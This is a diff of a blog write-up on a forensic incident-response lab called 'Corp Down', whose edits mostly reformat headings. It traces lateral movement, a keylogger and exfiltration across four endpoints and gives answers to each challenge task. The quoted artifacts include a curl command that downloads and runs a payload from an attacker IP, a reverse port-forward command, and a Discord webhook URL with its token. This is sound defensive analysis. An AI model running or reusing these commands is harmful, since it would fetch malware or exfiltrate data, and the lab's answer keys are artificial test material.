@@ -14,19 +14,19 @@ tags:
 cover: "/images/covers/corpdown-2.png"
 ---
 
-### 1. Description
+## 1. Description
 * **Given:** triage collections from 3 Windows endpoints collected using `Velociraptor`, and a triage collection from 1 Linux endpoint collected using `CatScale`.
 * **Description:** A security breach was detected on TriDsk-WKS01 shortly after an employee returned from vacation. The TriDsk corporate IR team identified additional anomalous activity but prematurely initiated containment and eradication before completing identification, analysis, and scoping, limiting situational awareness. The threat actor observed IR interference and adapted their operations, accelerating lateral movement across the corporate network and leveraging existing persistence. This facilitated backup deletion and large-scale data exfiltration, culminating in a Corp Down scenario that rendered standard restoration procedures ineffective.
 * **Hints:**
     * No hint is given.
 * **Difficulty:** Hard 
 
-### 2. Investigation
+## 2. Investigation
 The challenge provides `Velociraptor` triage collections from 3 Windows endpoints (`TriDsk-WKS01`, `DC01`, `FS01`) and a `CatScale` triage collection from the Linux endpoint `APP01`.
 
 ![](/images/posts/corpdown-2/pic1.png)
 
-> Data on the Windows endpoints was collected using `Velociraptor`'s `Windows.KapeFiles.Targets` artifact. Each collection generally follows this structure:
+> **Velociraptor Triage Tree**: Data on the Windows endpoints was collected using `Velociraptor`'s `Windows.KapeFiles.Targets` artifact. Each collection generally follows this structure:
 > ```text
 > |-- <Hostname>
 >     |-- results
@@ -40,7 +40,7 @@ The challenge provides `Velociraptor` triage collections from 3 Windows endpoint
 >
 > The `results` folder holds query results and metadata listings of the collected files, while the actual forensic evidence lives mostly under `uploads`. Drive letters and paths inside the collection are URL-encoded, for example `C:` becomes `C%3A` and `\\.\C:` becomes `%5C%5C.%5CC%3A`.
 
-> A triage collected with `catscale` typically has the following structure:
+> **Catscale Triage Tree**: A triage collected with `catscale` typically has the following structure:
 > ```text
 > |-- catscale_out
 >     |-- Docker              (container information and Docker configs)
@@ -55,8 +55,8 @@ The challenge provides `Velociraptor` triage collections from 3 Windows endpoint
 > ```
 
 
-#### Phase 1: The First Endpoint
-##### Task 1:
+### Phase 1: The First Endpoint
+#### Task 1:
 ```text
 The threat actor abused an internal communication service between employees and shared a malicious file to facilitate lateral movement within the network. This activity is believed to have originated from TriDsk-WKS02 which was recently compromised. Provide the full path of the file that was downloaded.
 ```
@@ -104,7 +104,7 @@ From here we can piece together the attack chain on `TriDsk-WKS01`, and since ev
 
 So the answer is: `C:\Users\Martha\Downloads\TriDsk-OCT-2025_ReleaseNotes_v1.pdf.lnk`
 
-##### Task 2
+#### Task 2
 ```text
 The threat actor downloaded a keylogger to the endpoint to capture user keystrokes. Provide the exact URL used to download the keylogger.
 ```
@@ -167,7 +167,7 @@ powershell -Command C:\Users\Public\Music\temp.exe
 
 So the answer is: `http://93.121.68.219:8908/645.exe`.
 
-##### Task 3
+#### Task 3
 ```text
 The threat actor identified and abused a protocol that enabled pivoting to other endpoint within the environment. They used a tool to facilitate further lateral movement abusing this protocol. Find the full command line used to move laterally using port forwarding.
 ```
@@ -193,7 +193,7 @@ This also confirms that the protocol being abused is SSH.
 
 So the answer is: `powershell -Command C:\Users\martha\AppData\Local\Temp\svchosts.exe client --fingerprint YyOMHvo9v7CraOiZmWDmEuRvP6fiIsIeroYRZUqq7f0= 93.121.68.219:8080 R:8000:10.101.1.12:22`.
 
-##### Task 4
+#### Task 4
 ```text
 To force the user to re-enter their credentials for credential harvesting, the threat actor deployed a script that continuously monitors for the execution of the process related to the protocol being abused and immediately terminates it. Provide the process termination time.
 ```
@@ -218,9 +218,9 @@ TriDsk-WKS01 (10.101.2.7) -- SSH --> APP01 (10.101.1.12:22)
 
 Inside `catscale_out\Logs`, there's an archive named `app01-20251226-1001-var-log.tar.gz`. Extracting it gives us the entire `/var/log` directory from `APP01`, including the persistent systemd journal and `wtmp`:
 
-> * */var/log/journal/*: stores binary persistent journals created by `systemd-journald`. These journals record kernel, service, and user session events across reboots and can be queried with `journalctl`, including offline collections via `--directory`. You can read more about it [here](https://www.freedesktop.org/software/systemd/man/latest/systemd-journald.service.html).
->
-> * *wtmp*: a binary database recording login/logout history, session durations, and reboots/shutdowns. The `last` command reads this file to display the user, terminal, source host, and session timeframe. You can read more about wtmp [here](https://man7.org/linux/man-pages/man5/utmp.5.html).
+> **/var/log/journal/**: stores binary persistent journals created by `systemd-journald`. These journals record kernel, service, and user session events across reboots and can be queried with `journalctl`, including offline collections via `--directory`. You can read more about it [here](https://www.freedesktop.org/software/systemd/man/latest/systemd-journald.service.html).
+
+> **wtmp**: a binary database recording login/logout history, session durations, and reboots/shutdowns. The `last` command reads this file to display the user, terminal, source host, and session timeframe. You can read more about wtmp [here](https://man7.org/linux/man-pages/man5/utmp.5.html).
 
 So we can query the journal for `sshd` events on `2025-12-26` starting from when the attacker ran the script:
 
@@ -250,7 +250,7 @@ An important thing to note is that this wasn't the attacker's lateral movement y
 
 So the answer is: `2025-12-26 00:52:51`
 
-##### Task 5
+#### Task 5
 ```text
 Identify the time interval (in milliseconds) that the keylogger waits before sending captured data to the server.
 ```
@@ -279,7 +279,7 @@ Here `v63` is initialized to `clock()` at the start of the function. That means 
 
 So the answer is: `1200000`.
 
-##### Task 6
+#### Task 6
 ```text
 The keylogger exfiltrated captured data to a remote server. Provide the full destination URL.
 ```
@@ -292,8 +292,8 @@ The attacker's exfiltration endpoint is a Discord webhook, which lines up with w
 
 So the answer is: `https://discord.com/api/webhooks/1452445434894221455/pKIO5TZGrGL7KaWLb_H03S61nI9OcRe_UKvEHhOBgG507IyprUxzYzBSOyTj46c2AVCY`
 
-#### Phase 2: The Second Endpoint
-##### Task 7
+### Phase 2: The Second Endpoint
+#### Task 7
 ```text
 After harvesting credentials, the threat actor moved laterally to another endpoint. When did they successfully authenticate to the new endpoint?
 ```
@@ -324,7 +324,7 @@ Also, even though PAM logged `authentication success` at `01:33:02`, the SSH ser
 
 So the answer is: `2025-12-26 01:33:03`
 
-##### Task 8
+#### Task 8
 ```text
 After moving laterally to the second system, the threat actor downloaded two malicious executables. When was the second executable file downloaded?
 ```
@@ -351,7 +351,7 @@ The timestamps in the timeline include a `+0200` offset, so converting to UTC gi
 
 So the answer is: `2025-12-26 01:50:20`
 
-##### Task 9
+#### Task 9
 ```text
 The threat actor established persistence on this newly compromised endpoint after successfully escalating privileges. What is the full command that is executed as part of the persistence mechanism?
 ```
@@ -397,7 +397,7 @@ It downloads `updat3` into a hidden file `/dev/shm/.upd`, marks it executable, a
 
 So the answer is: `curl -fsSL http://93.121.68.219:8908/updat3 -o /dev/shm/.upd&& chmod +x /dev/shm/.upd&& /dev/shm/.upd`
 
-##### Task 10
+#### Task 10
 ```text
 Determine the total dwell time, in minutes, that the threat actor spent on the second endpoint.
 ```
@@ -431,8 +431,8 @@ Alternatively, checking `wtmp` confirms the exact same session from `10.101.2.7`
 
 So the answer is: `230.42`
 
-#### Phase 3: The Third Endpoint
-##### Task 11 & Task 12
+### Phase 3: The Third Endpoint
+#### Task 11 & Task 12
 ```text
 The threat actor performed lateral movement from Second Compromised Endpoint to another endpoint. Which alternative user account was used to access the target endpoint?
 ```
@@ -475,7 +475,7 @@ So the answer to Task 11 is: `FileSrv_Admin`
 
 And the answer to Task 12 is: `powershell -c Start-Process C:\Users\Administrator\Music\update.exe`
 
-##### Task 13
+#### Task 13
 ```text
 What is the full file path associated with the malicious service created on the third compromised endpoint?
 ```
@@ -505,7 +505,7 @@ The SID in this event matches `FileSrv_Admin` from Task 11. The random service/b
 
 So the answer is: `\\127.0.0.1\ADMIN$\f94c290.exe`
 
-##### Task 14
+#### Task 14
 ```text
 When was Windows Defender real-time protection disabled on the endpoint?
 ```
@@ -516,7 +516,7 @@ This one is pretty straightforward: checking `Microsoft-Windows-Windows Defender
 
 So the answer is: `2025-12-26 02:48:44`
 
-##### Task 15
+#### Task 15
 ```text
 The threat actor created a new user account and added it to the 'Domain Admins' group. What is the name of the user account?
 ```
@@ -540,13 +540,13 @@ About 39 seconds later, Event ID `4728` shows that exact SID being added to the 
 
 So the answer is: `s1rx`
 
-#### Phase 4: The Fourth Endpoint
-##### Task 16
+### Phase 4: The Fourth Endpoint
+#### Task 16
 ```text
 The threat actor attempted to enable the RDP protocol on the endpoint but failed in doing so. They then moved laterally to another endpoint and successfully enabled RDP for remote access. When was RDP enabled?
 ```
 
-> *RDP (Remote Desktop Protocol): Microsoft's remote desktop protocol that lets users interact with a Windows machine's GUI, keyboard, and mouse over the network. It typically listens on TCP/UDP port `3389`, and on Windows it only accepts connections once Remote Desktop Services, the listener, and the corresponding firewall rules are enabled.*
+> **RDP (Remote Desktop Protocol)**: Microsoft's remote desktop protocol that lets users interact with a Windows machine's GUI, keyboard, and mouse over the network. It typically listens on TCP/UDP port `3389`, and on Windows it only accepts connections once Remote Desktop Services, the listener, and the corresponding firewall rules are enabled.
 
 That leaves only one endpoint left, which is also the fourth machine the attacker pivoted to: `FS01`. In `FS01`'s `Microsoft-Windows-Windows Firewall With Advanced Security/Firewall.evtx`, at `2025-12-26 04:14:10 UTC`, we see a series of Event ID `2005` entries showing Remote Desktop firewall rules being modified and switched to `Active: 1`.
 
@@ -562,7 +562,7 @@ Right after that, Event `7036` in `System.evtx` shows `Remote Desktop Services` 
 
 So the answer is: `2025-12-26 04:14:10`
 
-##### Task 17
+#### Task 17
 ```text
 After Enabling RDP on the fourth endpoint, when did the attacker successfully log in via RDP using the backdoor account?
 ```
@@ -577,7 +577,7 @@ Immediately afterward, Event `4672` assigns special privileges to the session, c
 
 So the answer is: `2025-12-26 04:23:02`
 
-##### Task 18
+#### Task 18
 ```text
 The threat actor identified an application used by the IT team, installed it using the installer file already on the system and abused it for data exfiltration. What is the application name and version?
 ```
@@ -590,11 +590,11 @@ Then at `04:38:03 UTC`, Event `11707` confirms that `WinSCP` finished installing
 
 ![](/images/posts/corpdown-2/pic46.png)
 
-> *WinSCP: an open-source file transfer client for Windows supporting SFTP, SCP, FTP, WebDAV, and S3. It can transfer files via GUI or command line, and it can save hostnames, usernames, local/remote directories, and credentials per session in the user's registry. You can read more about WinSCP [here](https://winscp.net/eng/docs/introduction).*
+> **WinSCP**: an open-source file transfer client for Windows supporting SFTP, SCP, FTP, WebDAV, and S3. It can transfer files via GUI or command line, and it can save hostnames, usernames, local/remote directories, and credentials per session in the user's registry. You can read more about WinSCP [here](https://winscp.net/eng/docs/introduction).
 
 So the answer is: `WinSCP 6.5.3`
 
-##### Task 19
+#### Task 19
 ```text
 What was the full file path of the staged data that the threat actor later exfiltrated?
 ```
@@ -621,7 +621,7 @@ Notice that the `FileReferenceNumber` stays the same across both records, provin
 
 So the answer is: `C:\Users\Public\Downloads\Backup.7z`
 
-##### Task 20
+#### Task 20
 ```text
 What username and password did the threat actor use to authenticate to the external exfiltration server?
 ```
@@ -654,7 +654,7 @@ There's a handy tool called [winscppasswd](https://github.com/anoopengineer/wins
 
 So the answer is: `s1rx:S1rx_vzNDP79yv`
 
-### 3. Questions and Answers
+## 3. Questions and Answers
 
 <table style="width: 100%; border-collapse: collapse; color: #ffffff; background-color: #1e1e1e; font-family: sans-serif;">
   <thead>
@@ -768,7 +768,7 @@ So the answer is: `s1rx:S1rx_vzNDP79yv`
   </tbody>
 </table>
 
-### 4. Attack chain
+## 4. Attack chain
 ```mermaid
 flowchart LR
     classDef initial fill:#d9ead3,stroke:#38761d,color:#000;
@@ -851,7 +851,7 @@ flowchart LR
     P3 -->|WMI and RDP| P4
 ```
 
-### 5. MITRE ATT&CK Mapping
+## 5. MITRE ATT&CK Mapping
 | Tactic | Technique | ID | Evidence from Investigation |
 |---|---|:---:|---|
 | Lateral Movement | Internal Spearphishing | T1534 | The attacker abused an internal communication service from the compromised WKS02 to send a malicious shortcut to Martha on WKS01. |
